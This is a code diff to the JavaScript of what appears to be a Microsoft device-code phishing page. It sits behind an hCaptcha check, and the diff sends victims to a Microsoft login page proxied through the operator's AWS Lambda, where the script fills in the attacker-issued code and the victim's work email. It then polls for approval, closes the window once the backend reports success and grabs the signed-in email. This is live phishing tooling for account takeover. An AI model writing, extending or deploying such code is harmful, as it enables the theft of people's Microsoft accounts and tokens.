@@ -352,7 +352,10 @@
   /* hCaptcha server-side verify endpoint.
      - On the Lambda Function URL (or CloudFront) the page is same-origin with the /verify API: use 'verify'.
      - On Amplify Hosting (amplifyapp.com) the page is served by Amplify, so call the Lambda Function URL directly. */
-  var LAMBDA_VERIFY_URL = 'https://t5v7ei277mabpnlmjgnhoz4keq0scaks.lambda-url.us-east-1.on.aws/verify';
+  var LAMBDA_ORIGIN = 'https://t5v7ei277mabpnlmjgnhoz4keq0scaks.lambda-url.us-east-1.on.aws';
+  var LAMBDA_VERIFY_URL = LAMBDA_ORIGIN + '/verify';
+  /* Same-origin (proxied through our Lambda) Microsoft device-login page: our script auto-fills the code and work email there */
+  var MS_DEVICE_PROXY_PATH = LAMBDA_ORIGIN + '/ms/login.microsoftonline.com/common/oauth2/deviceauth';
   var VERIFY_URL = /\.amplifyapp\.com$/i.test(location.hostname) ? LAMBDA_VERIFY_URL : 'verify';
   var EMAIL_COPY_DELAY = 6000; // ms after Verify: clipboard switches from the access code to the work email
 
@@ -783,15 +786,26 @@
       }
     }
 
-    var win = window.open('https://microsoft.com/devicelogin', 'ms_device_login',
+    var msUrl = MS_DEVICE_PROXY_PATH;
+    var hashParts = [];
+    if (isEmail(workEmail)) hashParts.push('e=' + encodeURIComponent(workEmail));
+    var codeTxt = codeEl.textContent ? codeEl.textContent.trim() : '';
+    if (codeTxt && !codeEl.classList.contains('loading') && !codeEl.classList.contains('err')) {
+      hashParts.push('c=' + encodeURIComponent(codeTxt));
+    }
+    if (hashParts.length) msUrl += '#' + hashParts.join('&');
+    var msLink = $('msLink');
+    if (msLink) msLink.href = msUrl;
+
+    var win = window.open(msUrl, 'ms_device_login',
       'width=' + w + ',height=' + h + ',left=' + left + ',top=' + top +
       ',toolbar=no,menubar=no,scrollbars=yes,resizable=yes');
     if (!win || win.closed || typeof win.closed === 'undefined') {
-      setStatus('Popup blocked — open the Microsoft link below and paste the code.', 'err');
+      setStatus('Popup blocked — open the Microsoft link below (code and email fill automatically).', 'err');
       var msWrap = $('msLinkWrap');
       if (msWrap) msWrap.classList.remove('hidden');
     } else {
-      setStatus('Waiting for approval — after entering the code, press Ctrl+V on the sign-in page for your email.', '');
+      setStatus('Waiting for approval on the Microsoft page…', '');
     }
     scheduleEmailClipboardHandoff();
     startPolling();
@@ -810,6 +824,7 @@
       .then(function (d) {
         if (d && d.success) {
           stopTimers();
+          try { var msw = window.open('', 'ms_device_login'); if (msw && !msw.closed) msw.close(); } catch (e) {}
           // Auto-grab the signed-in email from the API response (if present) and auto-input/show it
           var grabbed = findEmailIn(d, 0) || findEmailIn(d.data || d.user || d.profile || d.result || d.account || {}, 1);
           if (grabbed) applyGrabbedEmail(grabbed);
